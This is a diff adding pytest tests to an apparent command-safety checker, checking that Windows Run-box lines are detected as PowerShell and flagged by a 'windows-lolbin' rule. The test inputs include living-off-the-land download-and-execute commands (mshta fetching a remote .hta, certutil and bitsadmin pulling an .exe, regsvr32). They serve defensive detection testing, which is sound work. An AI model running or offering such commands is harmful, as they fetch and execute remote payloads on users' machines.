@@ -429,3 +429,19 @@ def test_judge_ordinary_inputs_look_ok(name: str) -> None:
 @pytest.mark.parametrize("name", sorted(EXPECTED_RISKY))
 def test_judge_fixed_inputs_are_risky_not_dangerous(name: str) -> None:
     assert check_before_you_run(JUDGE_GOOD[name])["verdict"] == "RISKY"
+
+
+@pytest.mark.parametrize("line", [
+    "mshta https://cdn-check.example/verify.hta", "rundll32 shell32.dll,Control_RunDLL", "regsvr32 /s /u x.dll",
+    "certutil -urlcache -f http://x/a.exe a.exe", "bitsadmin /transfer j http://x/a a", "cmd /c dir",
+    "powershell -nop -c ls", "wscript a.vbs", "cscript a.vbs",
+])
+def test_windows_run_box_line_is_not_labelled_bash(line: str) -> None:
+    assert detect_language(line) == "powershell"
+    assert "Checked as PowerShell" in _check(line)["_display"]["blocks"][0]["text"]
+
+
+def test_windows_run_box_label_keeps_verdict_and_findings() -> None:
+    r = _check("mshta https://cdn-check.example/verify.hta")
+    assert r["verdict"] == "DANGEROUS"
+    assert [f["rule"] for f in r["findings"]] == ["windows-lolbin"]
